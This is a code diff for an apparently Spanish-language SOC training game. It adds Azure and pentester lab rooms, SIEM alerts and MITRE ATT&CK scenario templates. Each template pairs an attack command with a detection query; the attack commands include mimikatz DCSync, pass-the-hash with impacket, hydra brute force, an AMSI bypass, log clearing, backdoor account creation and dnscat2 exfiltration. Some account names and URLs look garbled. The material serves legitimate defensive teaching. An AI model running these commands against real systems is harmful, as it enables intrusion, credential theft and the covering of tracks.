+      const b = document.getElementById(`${prefix}_tab_${t}`);
+      if (b) b.className = (t === tab) ? 'btn btn-sm btn-primary' : 'btn btn-sm';
+    });
+
+    const cliBox = document.getElementById(prefix === 'acad' ? 'labConsoleOutput' : 'siemConsoleOutput');
+    const cliInputRow = cliBox ? cliBox.parentElement.querySelector('.console-input-row') : null;
+    const cliQuick = document.getElementById(prefix === 'acad' ? 'labQuickCmds' : 'siemQuickCmds');
+
+    const showCli = (tab === 'cli');
+    if (cliBox) cliBox.style.display = showCli ? 'block' : 'none';
+    if (cliInputRow) cliInputRow.style.display = showCli ? 'flex' : 'none';
+    if (cliQuick) cliQuick.style.display = showCli ? 'flex' : 'none';
+
+    ['ws', 'logs', 'py'].forEach(v => {
+      const el = document.getElementById(`${prefix}_view_${v}`);
+      if (el) el.style.display = (tab === v) ? 'block' : 'none';
+    });
+
+    const xrayEl = document.getElementById(prefix === 'acad' ? 'labXrayBox' : 'siemConsoleXrayBox');
+    if (xrayEl && !showCli) {
+      const toolInfo = {
+        ws: { name: '🦈 Wireshark / PCAP', what: 'Inspecciona paquetes individuales (IP origen/destino, puerto lógico y carga útil HTTP/DNS).', watch: 'Filtra por protocolo o puerto para aislar la sesión exacta del incidente.' },
+        logs: { name: '📊 Visor SIEM / Logs', what: 'Permite filtrar eventos estructurados por severidad (HIGH/WARN), usuario, IP o palabra clave.', watch: 'Cruza la hora del evento con el usuario y el host afectado.' },
+        py: { name: '🐍 Automatización Python 3', what: 'Ejecuta scripts de parsing rápido sobre volúmenes de logs para extraer indicadores automáticamente.', watch: 'Revisa la salida amarilla inferior con los hallazgos filtrados.' }
+      }[tab];
+
+      xrayEl.innerHTML = [
+        '\x3cdiv class="xray-console-header">',
+        `  \x3cstrong style="color:#38bdf8; font-size:0.84rem;">🩻 X-Ray de Herramienta Activa — ${toolInfo.name}\x3c/strong>`,
+        `  \x3cspan class="xray-cmd-badge">${toolInfo.name}\x3c/span>`,
+        '\x3c/div>',
+        '\x3cdiv class="xray-step-grid">',
+        `  \x3cdiv class="xray-step-item xray-step-what">\x3cstrong>1. 🔍 ¿Para qué sirve esta vista?\x3c/strong>\x3cspan>${toolInfo.what}\x3c/span>\x3c/div>`,
+        `  \x3cdiv class="xray-step-item xray-step-watch">\x3cstrong>2. 🎯 ¿Qué debes buscar?\x3c/strong>\x3cspan>${toolInfo.watch}\x3c/span>\x3c/div>`,
+        '  \x3cdiv class="xray-step-item xray-step-next">\x3cstrong>3. ➡️ Siguiente paso:\x3c/strong>\x3cspan>Anota los indicadores en tu Cuaderno o responde la validación de la tarea.\x3c/span>\x3c/div>',
+        '\x3c/div>'
+      ].join('\n');
+    }
+  };
+
+  window.filterMultiWsTable = function (prefix) {
+    const q = (document.getElementById(`${prefix}_wsFilter`)?.value || '').toLowerCase();
+    document.querySelectorAll(`#${prefix}_wsTable tbody tr`).forEach(tr => {
+      tr.style.display = tr.textContent.toLowerCase().includes(q) ? '' : 'none';
+    });
+  };
+
+  window.filterMultiLogs = function (prefix) {
+    const q = (document.getElementById(`${prefix}_logFilter`)?.value || '').toLowerCase();
+    document.querySelectorAll(`#${prefix}_logLinesBox .multi-log-row`).forEach(row => {
+      row.style.display = row.textContent.toLowerCase().includes(q) ? 'block' : 'none';
+    });
+  };
+
+  window.runMultiPythonScript = function (prefix) {
+    const code = document.getElementById(`${prefix}_pyCode`)?.value || '';
+    const out = document.getElementById(`${prefix}_pyOut`);
+    if (!out) return;
+    const matches = code.match(/\[2026-12-11[^\n"]+/g) || [];
+    out.textContent = matches.length
+      ? `>>> python3 analyze_evidence.py\n${matches.map(m => `[HALLAZGO] ${m}`).join('\n')}\n>>> Ejecución completada (0 errores).`
+      : '>>> python3 analyze_evidence.py\n[OK] Script ejecutado correctamente.';
+    if (typeof playTacticalTone === 'function') playTacticalTone('success');
+  };
+
+  const prevRenderDeckAcad = window.renderActiveRoom;
+  if (typeof prevRenderDeckAcad === 'function') {
+    window.renderActiveRoom = function () {
+      prevRenderDeckAcad.apply(this, arguments);
+      const labOut = document.getElementById('labConsoleOutput');
+      if (!labOut) return;
+      const oldDeck = document.getElementById('acad_multiDeck');
+      if (oldDeck) oldDeck.remove();
+
+      const room = typeof getRoomById === 'function' ? getRoomById(state.activeRoomId) : { id: 'SOC1-01', title: 'Sala', num: 1, track: 'SOC1' };
+      const tNum = state.activeLabTaskNum || 1;
+      const ctx = getAcademyTaskContext(room.id, tNum);
+      const qObj = getAnalyticalQuestionForAcademy(room, tNum, ctx);
+
+      labOut.insertAdjacentHTML('beforebegin', buildMultiToolDeckHtml('acad', {
+        title: room.title,
+        host: qObj.host,
+        user: qObj.user,
+        srcIp: `10.10.6.${room.num}`,
+        dstIp: ctx.ip,
+        domain: ctx.domain,
+        port: qObj.port,
+        logFile: `evidencia_${tNum}.log`,
+        flag: qObj.flagStr
+      }));
+    };
+  }
+
+  const prevOpenWsDeck = window.openWorkspace;
+  if (typeof prevOpenWsDeck === 'function') {
+    window.openWorkspace = function (id) {
+      prevOpenWsDeck.apply(this, arguments);
+      const al = (state.alerts || []).find(a => a.id === id);
+      const siemOut = document.getElementById('siemConsoleOutput');
+      if (!al || !siemOut) return;
+      const oldDeck = document.getElementById('siem_multiDeck');
+      if (oldDeck) oldDeck.remove();
+
+      siemOut.insertAdjacentHTML('beforebegin', buildMultiToolDeckHtml('siem', {
+        title: al.name,
+        host: al.host || 'SRV-CORP-01',
+        user: al.user || 'operador',
+        srcIp: al.srcIp || '10.20.14.10',
+        dstIp: al.dstIp || '185.220.101.44',
+        domain: al.domain || al.dstIp,
+        port: 443,
+        logFile: al.logFile || 'siem_event.log',
+        flag: `CASE_${al.id}_VERIFIED`
+      }));
+    };
+  }
+})();
+/* ============================================================================
+   EXPANSIÓN INTEGRAL: AZURE SEC · JR PENTESTER & SECENG · DEFENDING AZURE
+   (UNIFICADO EN JUEGOS THM + MODO ACADEMIA + ALERTAS SIEM Y CARRERA SOC)
+   ============================================================================ */
+(function initAzureAndJrPentesterFullIntegration() {
+  // 1. NUEVAS SALAS PARA "🎮 JUEGOS & MISIONES (ESTILO THM)"
+  const AZURE_PENTEST_THM_GAMES = [
+    {
+      id: 'THM-AZ-01', lane: 'tutoriales', icon: '☁️', badge: 'Azure Sec', diff: 'Medio', time: '30 min', tag: 'Azure Sec · Entra ID', xp: 180,
+      title: 'Azure Sec: Robo de Tokens & Consentimiento OAuth',
+      story: 'Un usuario de Finanzas otorgó permisos Mail.ReadWrite a una aplicación maliciosa en Microsoft Entra ID. Audita los registros de inicio de sesión y revoca la sesión comprometida.',
+      ip: '10.130.240.15', flag: 'THM{AZURE_ENTRA_OAUTH_REVOKED}',
+      steps: [
+        { cmd: 'entra-signin-audit --user l.rojas@https://onmicrosoft.com', hint: 'Audita los inicios de sesión y aplicaciones OAuth autorizadas en Entra ID.', out: '[EntraID] App: "PDF-Viewer-Pro" | Permisos: Mail.ReadWrite | IP: 185.220.101.90 | Token: THM{AZURE_ENTRA_OAUTH_REVOKED}', xray: 'El consentimiento ilícito de aplicaciones OAuth permite leer correos sin necesitar la contraseña del usuario.' },
+        { cmd: 'entra-tokens --revoke l.rojas@https://onmicrosoft.com', hint: 'Revoca los Refresh Tokens activos de la cuenta comprometida.', out: '[Azure AD] Refresh Tokens revocados exitosamente. Sesión maliciosa terminada.', xray: 'Revocar sesiones invalida de inmediato los tokens robados.' }
+      ],
+      improvements: ['Restringir en Entra ID el consentimiento de aplicaciones solo a administradores verificados.']
+    },
+    {
+      id: 'THM-AZ-02', lane: 'desafios', icon: '🛡️', badge: 'Defending Azure', diff: 'Difícil', time: '40 min', tag: 'Defending Azure · Sentinel', xp: 240,
+      title: 'Defending Azure: Caza en Sentinel KQL & Key Vault',
+      story: 'Microsoft Defender for Cloud alertó lectura masiva de secretos en un Azure Key Vault productivo. Usa consultas KQL para rastrear el Principal ID atacante.',
+      ip: '10.130.241.30', flag: 'THM{DEFENDING_AZURE_SENTINEL_KQL}',
+      steps: [
+        { cmd: 'kql-query "AzureDiagnostics | where ResourceType == \'VAULTS\' | project CallerIPAddress, OperationName"', hint: 'Consulta los logs de diagnóstico de Azure Key Vault mediante KQL.', out: 'CallerIPAddress: 91.240.118.44 | OperationName: SecretGet | SecretName: ProdDB-ConnString', xray: 'KQL permite filtrar millones de registros en Microsoft Sentinel en segundos.' },
+        { cmd: 'cloudtrail-audit --azure-kv-lock ProdKeyVault', hint: 'Verifica el bloqueo de acceso y extrae el identificador de custodia.', out: '[Sentinel IR] Firewall de Key Vault activado -> Flag: THM{DEFENDING_AZURE_SENTINEL_KQL}', xray: 'Habilitar Private Endpoints y Firewall en Key Vault impide accesos desde IPs públicas.' }
+      ],
+      improvements: ['Configurar alertas analíticas en Microsoft Sentinel ante operaciones SecretList o SecretGet anómalas.']
+    },
+    {
+      id: 'THM-JRP-01', lane: 'amenazas', icon: '🗡️', badge: 'Jr Pentester & SecEng', diff: 'Medio', time: '35 min', tag: 'Jr Pentester & SecEng', xp: 210,
+      title: 'Jr Pentester & SecEng: SSRF + Hardening de API',
+      story: 'Como Jr Pentester & Security Engineer, explota un fallo SSRF en un microservicio interno y valida la regla de parcheo en el WAF.',
+      ip: '10.130.242.50', flag: 'THM{JR_PENTESTER_SECENG_MASTER}',
+      steps: [
+        { cmd: 'curl -s "http://10.130.242"', hint: 'Prueba acceso SSRF hacia el servicio de metadatos de la instancia.', out: '{"compute":{"name":"vm-seceng-01","subscriptionId":"THM{JR_PENTESTER_SECENG_MASTER}"}}', xray: 'SSRF permite forzar al servidor a consultar recursos internos no expuestos.' },
+        { cmd: 'burp-repeater --verify-patch http://10.130.242', hint: 'Valida como Security Engineer que la lista blanca de dominios bloquea IPs link-local.', out: '[SecEng Check] HTTP 403 Forbidden: Metadata IP Blocked by Allowlist.', xray: 'Un Security Engineer no solo explota el fallo, sino que valida que la corrección funcione.' }
+      ],
+      improvements: ['Aplicar validación estricta de esquemas/dominios permitidos y exigir cabeceras Metadata:true.']
+    },
+    {
+      id: 'THM-AZ-03', lane: 'desafios', icon: '🔐', badge: 'Defending Azure', diff: 'Medio', time: '35 min', tag: 'Defending Azure · NSG', xp: 210,
+      title: 'Defending Azure: Bypass de NSG & Exfiltración Blob',
+      story: 'Una regla mal configurada en un Network Security Group (NSG) dejó abierto el puerto 22/3389 en una subred de Azure. Audita los NSG Flow Logs y contiene la fuga.',
+      ip: '10.130.243.88', flag: 'THM{AZURE_NSG_FLOW_DEFENSE_26}',
+      steps: [
+        { cmd: 'kql-query "AzureNetworkAnalytics_CL | where FlowStatus_s == \'A\' and DestPort_d == 3389"', hint: 'Filtra flujos permitidos (Allowed) hacia puertos administrativos en NSG Flow Logs.', out: 'SrcIP: 185.220.101.77 -> VM: vm-az-prod02 | Port: 3389 | Tag: THM{AZURE_NSG_FLOW_DEFENSE_26}', xray: 'Los NSG Flow Logs permiten detectar conexiones entrantes permitidas por reglas demasiado amplias (0.0.0.0/0).' },
+        { cmd: 'firewall-block --azure-nsg Deny-RDP-Any', hint: 'Aplica regla de denegación prioritaria en el NSG de Azure.', out: '[Azure Network] Regla Deny-RDP-Any aplicada (Prioridad 100).', xray: 'Usa Azure Bastion o Just-In-Time (JIT) VM Access en lugar de abrir RDP/SSH a internet.' }
+      ],
+      improvements: ['Activar Just-In-Time (JIT) VM Access en Microsoft Defender for Cloud.']
+    }
+  ];
+
+  // Registrar estas 4 salas en el catálogo de Juegos THM
+  const prevPoolAzure = window.getAllThmGamesPool;
+  window.getAllThmGamesPool = function () {
+    const base = typeof prevPoolAzure === 'function' ? prevPoolAzure() : [];
+    const merged = new Array();
+    base.forEach(x => merged.push(x));
+    AZURE_PENTEST_THM_GAMES.forEach(item => {
+      if (!merged.some(x => x.id === item.id)) merged.push(item);
+    });
+    return merged;
+  };
+
+  // Ampliar también el generador infinito de Juegos THM con plantillas de Azure Sec y Jr Pentester
+  const prevGenThm = window.generateInfiniteThmGame;
+  window.generateInfiniteThmGame = function () {
+    if (Math.random() < 0.5 && typeof prevGenThm === 'function') {
+      prevGenThm.apply(this, arguments);
+      return;
+    }
+    const num = window.getAllThmGamesPool().length + 1;
+    const ip = `10.130.${Math.floor(20 + Math.random() * 210)}.${Math.floor(10 + Math.random() * 220)}`;
+    const isAzure = num % 2 === 0;
+    const newGame = isAzure ? {
+      id: `THM-INF-AZ-${num}`, lane: 'desafios', icon: '☁️', badge: 'Defending Azure', diff: 'Medio', time: '30 min', tag: 'Defending Azure', xp: 200,
+      title: `Defending Azure: Incidente Sentinel #${num}`,
+      story: `Detecta y contiene una escalación de privilegios sobre Azure RBAC en el entorno ${ip}.`,
+      ip, flag: `THM{AZURE_SENTINEL_DEFENSE_${num}}`,
+      steps: [
+        { cmd: `kql-query "AuditLogs | where OperationName contains 'role'"`, hint: 'Audita asignaciones recientes de roles privilegiados en Entra ID.', out: `[Sentinel] Asignación anómala Global Administrator -> THM{AZURE_SENTINEL_DEFENSE_${num}}`, xray: 'Monitorea siempre cambios en roles privilegiados de Azure.' }
+      ],
+      improvements: ['Implementar Privileged Identity Management (PIM) con aprobación y MFA obligatorio.']
+    } : {
+      id: `THM-INF-JRP-${num}`, lane: 'amenazas', icon: '🗡️', badge: 'Jr Pentester & SecEng', diff: 'Medio', time: '35 min', tag: 'Jr Pentester & SecEng', xp: 210,
+      title: `Jr Pentester & SecEng: Auditoría API #${num}`,
+      story: `Evalúa la seguridad de un endpoint REST en ${ip} y valida la mitigación de ingeniería de seguridad.`,
+      ip, flag: `THM{JRP_SECENG_AUDIT_${num}}`,
+      steps: [
+        { cmd: `nmap -sV -p 80,443 ${ip}`, hint: 'Enumera los servicios web activos.', out: `443/tcp open https Node.js Express API -> THM{JRP_SECENG_AUDIT_${num}}`, xray: 'La enumeración precisa es el primer paso de todo Jr Pentester.' }
+      ],
+      improvements: ['Aplicar Rate Limiting, validación de esquemas JSON y cabeceras de seguridad HTTP.']
+    };
+
+    state.thmCustomGames.unshift(newGame);
+    saveState(`Sala Azure/SecEng ${newGame.id} generada`);
+    showToast(`♾️ Nueva sala creada: ${newGame.title} (+${newGame.xp} XP)`);
+    if (typeof renderThmGamesHub === 'function') renderThmGamesHub();
+  };
+
+  // 2. INYECTAR ALERTAS DE AZURE SEC, DEFENDING AZURE Y JR PENTESTER EN CONSOLA SIEM & CARRERA SOC
+  const AZURE_SIEM_ALERTS = [
+    { name: '[Azure Sec · Entra ID] Consentimiento OAuth Malicioso (Mail.ReadWrite)', cat: 'SPLUNK_AUTH', sev: 'Critical', verdict: 'True Positive', summary: 'Se registró concesión de permisos de lectura/escritura de correo a una aplicación empresarial no verificada.', xray: 'Revoca sesiones y tokens en Entra ID (SOAR 3) y escala investigación (SOAR 4).' },
+    { name: '[Defending Azure · Sentinel] Lectura Anómala de Secretos en Azure Key Vault', cat: 'EDR', sev: 'Critical', verdict: 'True Positive', summary: 'Microsoft Defender for Cloud detectó extracción masiva de secretos desde una IP externa no autorizada.', xray: 'Bloquea la IP en NSG/Firewall (SOAR 2) y rota los secretos expuestos (SOAR 3).' },
+    { name: '[Defending Azure · NSG] Tráfico RDP/3389 Entrante Permitido desde Internet', cat: 'NETWORK_IDS', sev: 'High', verdict: 'True Positive', summary: 'NSG Flow Logs reportó conexión administrativa exitosa hacia VM productiva sin pasar por Azure Bastion.', xray: 'Aísla la máquina virtual afectada (SOAR 1) y bloquea el origen (SOAR 2).' },
+    { name: '[Jr Pentester & SecEng] Escaneo Autorizado de Validación de Parche WAF', cat: 'NETWORK_IDS', sev: 'Low', verdict: 'False Positive', summary: 'Pruebas controladas ejecutadas desde la IP interna del equipo de Security Engineering.', xray: 'Actividad interna autorizada y documentada; cierra como False Positive (SOAR 5).' }
+  ];
+
+  if (typeof INFINITE_SIEM_BLUEPRINTS !== 'undefined' && Array.isArray(INFINITE_SIEM_BLUEPRINTS)) {
+    AZURE_SIEM_ALERTS.forEach(item => {
+      if (!INFINITE_SIEM_BLUEPRINTS.some(x => x.name === item.name)) {
+        INFINITE_SIEM_BLUEPRINTS.unshift(item);
+      }
+    });
+  }
+
+  // 3. AÑADIR SALAS DEDICADAS EN MODO ACADEMIA (AZURE SEC, DEFENDING AZURE, JR PENTESTER & SECENG)
+  if (typeof ROOMS !== 'undefined' && Array.isArray(ROOMS)) {
+    const extraAcademyRooms = [
+      { id: 'CLOUD-AZ1', track: 'CLOUD', num: 61, title: 'Azure Sec: Entra ID, Tokens & Conditional Access', badge: 'Azure Sec' },
+      { id: 'CLOUD-AZ2', track: 'CLOUD', num: 62, title: 'Defending Azure: Microsoft Sentinel KQL & Key Vault', badge: 'Defending Azure' },
+      { id: 'PT1-SE1', track: 'PT1', num: 61, title: 'Jr Pentester & SecEng: Explotación y Remediación', badge: 'SecEng' }
+    ];
+    extraAcademyRooms.forEach(r => {
+      if (!ROOMS.some(x => x.id === r.id)) {
+        ROOMS.push(r);
+      }
+    });
+  }
+})();
+/* ============================================================================
+   MOTOR PROCEDURAL INFINITO MITRE ATT&CK (12 TÁCTICAS EN SIEM, CARRERA, THM Y ACADEMIA)
+   ============================================================================ */
+(function initInfiniteMitreProceduralEngine() {
+  const MITRE_PROCEDURAL_TEMPLATES = [
+    {
+      tactic: 'Acceso Inicial', mitre: 'T1566', cat: 'PHISHING', sev: 'High', verdict: 'True Positive',
+      title: 'Campaña de Phishing con Adjunto ISO Malicioso',
+      redCmd: 'mount adjunto_factura.iso && wscript payload.lnk',
+      blueCmd: 'wevtutil qe Microsoft-Windows-Sysmon/Operational /q:"*[System[EventID=1]]"',
+      out: '[Sysmon ID 1] Parent=explorer.exe -> Image=powershell.exe -nop -w hidden (Mounted ISO .lnk)',
+      summary: 'Usuario montó imagen ISO adjunta ejecutando acceso directo .lnk con PowerShell oculto.',
+      xray: 'Las imágenes ISO evaden Mark-of-the-Web; contiene correo/tokens (SOAR 3) y aísla host (SOAR 1).'
+    },
+    {
+      tactic: 'Acceso Inicial', mitre: 'T1110', cat: 'FIREWALL_ACL', sev: 'Critical', verdict: 'True Positive',
+      title: 'Fuerza Bruta SSH y Acceso Exitoso en Servidor Linux',
+      redCmd: 'hydra -l operador -P rockyou.txt ssh://<IP> -t 4',
+      blueCmd: 'grep -E "Failed password|Accepted password" /var/log/auth.log',
+      out: '[auth.log] 142 Failed password for operador -> Accepted password for operador from <SRC_IP> port 22',
+      summary: '142 intentos fallidos en puerto 22 seguidos de sesión SSH aceptada para usuario operador.',
+      xray: 'Bloquea la IP origen en perímetro (SOAR 2) y aísla el nodo comprometido (SOAR 1).'
+    },
+    {
+      tactic: 'Ejecución & Persistencia', mitre: 'T1547.001', cat: 'EDR', sev: 'High', verdict: 'True Positive',
+      title: 'Manipulación de Registros RunOnce & Tarea Programada Oculta',
+      redCmd: 'reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v SysUpd /d C:\\Temp\\svc.exe',
+      blueCmd: 'wevtutil qe Microsoft-Windows-Sysmon/Operational /q:"*[System[EventID=13]]"',
+      out: '[Sysmon ID 13] RegistryEvent: TargetObject=...\\RunOnce\\SysUpd | Details=C:\\Temp\\svc.exe',
+      summary: 'Sysmon ID 13 y Event ID 4698 detectaron persistencia en RunOnce y tarea programada oculta.',
+      xray: 'Asegura arranque tras reinicio; contiene host (SOAR 1) y escala limpieza a L2 (SOAR 4).'
+    },
+    {
+      tactic: 'Defense Evasion', mitre: 'T1562.001', cat: 'EDR', sev: 'Critical', verdict: 'True Positive',
+      title: 'Bypass de AMSI en PowerShell (Event ID 4104)',
+      redCmd: 'powershell -c "[Ref].Assembly.GetType(\'System.Management.Automation.AmsiUtils\')"',
+      blueCmd: 'wevtutil qe Microsoft-Windows-PowerShell/Operational /q:"*[System[EventID=4104]]"',
+      out: '[EventID 4104] ScriptBlock: AmsiUtils -> amsiInitFailed = true (Bypass en memoria)',
+      summary: 'PowerShell Script Block Logging (4104) capturó parche en memoria con cadena amsiInitFailed.',
+      xray: 'Desactiva el escaneo de Defender en memoria; aísla de inmediato el endpoint (SOAR 1).'
+    },
+    {
+      tactic: 'Defense Evasion', mitre: 'T1070.001', cat: 'SPLUNK_AUTH', sev: 'Critical', verdict: 'True Positive',
+      title: 'Borrado de Logs de Eventos (wevtutil cl Security · Event 1102)',
+      redCmd: 'wevtutil cl Security && wevtutil cl System',
+      blueCmd: 'wevtutil qe Security /q:"*[System[EventID=1102]]"',
+      out: '[EventID 1102] The audit log was cleared | SubjectUser=<USER> | Host=<HOST>',
+      summary: 'Event ID 1102 registró limpieza deliberada del registro de auditoría de Seguridad.',
+      xray: 'Intento grave de encubrimiento forense; escala a CSIRT (SOAR 4) y aísla host (SOAR 1).'
+    },
+    {
+      tactic: 'Defense Evasion', mitre: 'T1574.002', cat: 'REVERSE_ENG', sev: 'High', verdict: 'True Positive',
+      title: 'DLL Side-Loading en Binario Firmado (Sysmon ID 7)',
+      redCmd: 'copy payload.dll C:\\Users\\Public\\version.dll && start updater.exe',
+      blueCmd: 'wevtutil qe Microsoft-Windows-Sysmon/Operational /q:"*[System[EventID=7]]"',
+      out: '[Sysmon ID 7] Image=updater.exe (Signed) -> ImageLoaded=C:\\Users\\Public\\version.dll (Signed=false)',
+      summary: 'Sysmon ID 7 detectó ejecutable legítimo cargando DLL sin firma desde ruta pública.',
+      xray: 'Evasión por secuestro de carga DLL; aísla endpoint (SOAR 1) y bloquea IOCs (SOAR 2).'
+    },
+    {
+      tactic: 'Privilege Escalation', mitre: 'T1543.003', cat: 'EDR', sev: 'Critical', verdict: 'True Positive',
+      title: 'Abuso de Servicios Windows (Unquoted Service Path · Event 7045)',
+      redCmd: 'sc config VulnSvc binPath= "C:\\Program Files\\App\\evil.exe"',
+      blueCmd: 'wevtutil qe Security /q:"*[System[EventID=7045 or EventID=4697]]"',
+      out: '[EventID 7045] ServiceName=VulnSvc | ImagePath=C:\\Program Files\\App\\evil.exe | Account=LocalSystem',
+      summary: 'Event ID 7045 registró modificación de binario de servicio ejecutándose como NT AUTHORITY\\SYSTEM.',
+      xray: 'Escalación local a SYSTEM confirmada; contiene host (SOAR 1) y escala a L2 (SOAR 4).'
+    },
+    {
+      tactic: 'Credential Access', mitre: 'T1003.006', cat: 'SPLUNK_AUTH', sev: 'Critical', verdict: 'True Positive',
+      title: 'Ataque DCSync Replicación krbtgt (Event ID 4662)',
+      redCmd: 'mimikatz "lsadump::dcsync /domain:corp.local /user:krbtgt"',
+      blueCmd: 'wevtutil qe Security /q:"*[System[EventID=4662]]"',
+      out: '[EventID 4662] Subject=<HOST>$ | Properties=DS-Replication-Get-Changes-All (Target: krbtgt)',
+      summary: 'Event ID 4662 detectó petición DS-Replication-Get-Changes-All desde cuenta no-DC.',
+      xray: 'Compromiso crítico de dominio (Golden Ticket risk); escala urgente a CSIRT (SOAR 4).'
+    },
+    {
+      tactic: 'Discovery', mitre: 'T1087', cat: 'SPLUNK_AUTH', sev: 'High', verdict: 'True Positive',
+      title: 'Enumeración Active Directory con BloodHound / SharpHound',
+      redCmd: 'SharpHound.exe -c All --domain corp.local',
+      blueCmd: 'splunk "index=ad_ldap | stats count by src_ip | where count > 1000"',
+      out: '[AD Telemetry] src_ip=<SRC_IP> | ldap_queries=2,410 en 15s | smb_session_enum=48 hosts',
+      summary: 'Pico masivo de consultas LDAP y barrido de sesiones SMB hacia múltiples hosts internos.',
+      xray: 'Mapeo previo a escalación Domain Admin; contiene estación origen (SOAR 1).'
+    },
+    {
+      tactic: 'Lateral Movement', mitre: 'T1550.002', cat: 'SPLUNK_AUTH', sev: 'Critical', verdict: 'True Positive',
+      title: 'Pass-the-Hash (PtH) vía SMB/WMI (Event ID 4624 Type 9/3)',
+      redCmd: 'impacket-psexec -hashes :8846f7eaee8fb117ad06bdd830b7586c Administrator@<IP>',
+      blueCmd: 'wevtutil qe Security /q:"*[System[EventID=4624]]"',
+      out: '[EventID 4624] LogonType=9 (NewCredentials) | AuthPackage=NtLmSsp | SrcIP=<SRC_IP>',
+      summary: 'Autenticación de red NTLM (NtLmSsp) Logon Type 9/3 sin uso de Kerberos entre servidores.',
+      xray: 'Movimiento lateral con hash NTLM; aísla nodos afectados (SOAR 1) y revoca sesiones (SOAR 3).'
+    },
+    {
+      tactic: 'Exfiltration', mitre: 'T1048', cat: 'NETWORK_IDS', sev: 'Critical', verdict: 'True Positive',
+      title: 'Exfiltración por DNS Tunneling TXT Alta Entropía (Sysmon ID 22)',
+      redCmd: 'dnscat2-client --dns server=<IP> --secret=exfil26',
+      blueCmd: 'tshark -r dns_exfil.pcap -Y "dns.qry.type == 16"',
+      out: '[Sysmon ID 22 / DNS] Query=6b4d795365637265744b6579.exfil-sync.net (Type=TXT, Len=74)',
+      summary: 'Sysmon ID 22 y Zeek detectaron consultas DNS TXT con subdominios codificados de >60 caracteres.',
+      xray: 'Fuga de datos encubierta por DNS; bloquea dominio/IP (SOAR 2) y aísla host (SOAR 1).'
+    },
+    {
+      tactic: 'Impact & Backdoor', mitre: 'T1136', cat: 'SPLUNK_AUTH', sev: 'Critical', verdict: 'True Positive',
+      title: 'Creación de Cuenta Backdoor Oculta soporte$ (Event 4720/4732)',
+      redCmd: 'net user soporte$ Pass123! /add && net localgroup Administrators soporte$ /add',
+      blueCmd: 'wevtutil qe Security /q:"*[System[EventID=4720 or EventID=4732]]"',
+      out: '[EventID 4720] TargetUser=soporte$ | [EventID 4732] MemberAdded=soporte$ -> Group=Administrators',
+      summary: 'Event ID 4720 creó usuario oculto soporte$ y Event ID 4732 lo añadió a Administradores.',
+      xray: 'Puerta trasera administrativa; revoca/deshabilita cuenta (SOAR 3) y escala a L2 (SOAR 4).'
+    }
+  ];
+
+  // 1. Inyectar las 12 plantillas en el Generador Infinito de Consola SIEM y Carrera SOC
+  if (typeof INFINITE_SIEM_BLUEPRINTS !== 'undefined' && Array.isArray(INFINITE_SIEM_BLUEPRINTS)) {
+    MITRE_PROCEDURAL_TEMPLATES.forEach(t => {
+      const fullName = `[${t.tactic} · ${t.mitre}] ${t.title}`;
+      if (!INFINITE_SIEM_BLUEPRINTS.some(x => x.name === fullName)) {
+        INFINITE_SIEM_BLUEPRINTS.unshift({
+          name: fullName,
+          cat: t.cat,
+          sev: t.sev,
+          verdict: t.verdict,
+          summary: t.summary,
+          xray: t.xray
+        });
+      }
+    });
+  }
+
+  // 2. Añadir los 12 vectores al Generador Infinito de Salas en Modo Academia
+  if (typeof INF_VECTORS_POOL !== 'undefined' && Array.isArray(INF_VECTORS_POOL)) {
+    MITRE_PROCEDURAL_TEMPLATES.forEach(t => {
+      const label = `${t.title} (${t.mitre})`;
+      if (!INF_VECTORS_POOL.includes(label)) {
+        INF_VECTORS_POOL.unshift(label);
+      }
+    });
+  }
+
+  // 3. Ampliar el Generador Infinito de Juegos THM para crear escenarios procedurales de estas 12 tácticas
+  const prevGenThmInf = window.generateInfiniteThmGame;
+  window.generateInfiniteThmGame = function () {
+    // 65% de probabilidad de usar una de las 12 tácticas MITRE avanzadas con parámetros aleatorios únicos
+    if (Math.random() < 0.65 || typeof prevGenThmInf !== 'function') {
+      const num = (typeof getAllThmGamesPool === 'function' ? getAllThmGamesPool().length : 20) + 1;
+      const tpl = MITRE_PROCEDURAL_TEMPLATES[Math.floor(Math.random() * MITRE_PROCEDURAL_TEMPLATES.length)];
+      const ip = `10.130.${Math.floor(20 + Math.random() * 210)}.${Math.floor(10 + Math.random() * 220)}`;
+      const srcIp = `10.20.${Math.floor(10 + Math.random() * 40)}.${Math.floor(15 + Math.random() * 200)}`;
+      const host = `SRV-PROD-${Math.floor(10 + Math.random() * 89)}`;
+      const usersPool = new Array('adm_tier0', 'svc_backup', 'operador', 'c.rodriguez');
+      const user = usersPool[Math.floor(Math.random() * usersPool.length)];
+      const flag = `THM{${tpl.mitre.replace('.', '_')}_${num}_${Math.floor(100 + Math.random() * 899)}}`;
+
+      const renderedOut = tpl.out
+        .replace(/<IP>/g, ip)
+        .replace(/<SRC_IP>/g, srcIp)
+        .replace(/<HOST>/g, host)
+        .replace(/<USER>/g, user);
+
+      const newGame = {
+        id: `THM-MITRE-${num}`,
+        lane: num % 2 === 0 ? 'desafios' : 'amenazas',
+        icon: '⚔️',
+        badge: `${tpl.tactic} · ${tpl.mitre}`,
+        diff: tpl.sev === 'Critical' ? 'Difícil' : 'Medio',
+        time: '35 min',
+        tag: `${tpl.tactic} (${tpl.mitre})`,
+        xp: tpl.sev === 'Critical' ? 240 : 190,
+        title: `${tpl.title} #${num}`,
+        story: `${tpl.summary} Audita el activo ${host} (${ip}) aplicando correlación ofensiva y defensiva.`,
+        ip,
+        flag,
+        steps: [
+          {
+            cmd: tpl.redCmd.replace(/<IP>/g, ip),
+            hint: `Simula/identifica el vector ofensivo (${tpl.mitre}) hacia ${ip}.`,
+            out: `[Red Trace] Vector ${tpl.mitre} ejecutado contra ${host} (${ip}).`,
+            xray: `Táctica ${tpl.tactic}: así se origina el evento en el sistema objetivo.`
+          },
+          {
+            cmd: tpl.blueCmd.replace(/<IP>/g, ip),
+            hint: 'Inspecciona la telemetría forense / Event ID generado en el SIEM.',
+            out: `${renderedOut}\n[Custodia Verificada] Flag: ${flag}`,
+            xray: tpl.xray
+          }
+        ],
+        improvements: new Array(tpl.xray)
+      };
+
+      state.thmCustomGames = state.thmCustomGames || new Array();
+      state.thmCustomGames.unshift(newGame);
+      saveState(`Misión infinita MITRE ${newGame.id} generada`);
+      showToast(`♾️ Nueva misión MITRE generada: ${newGame.title} (+${newGame.xp} XP)`);
+      if (typeof renderThmGamesHub === 'function') renderThmGamesHub();
+      return;
+    }
+
+    prevGenThmInf.apply(this, arguments);
+  };
+
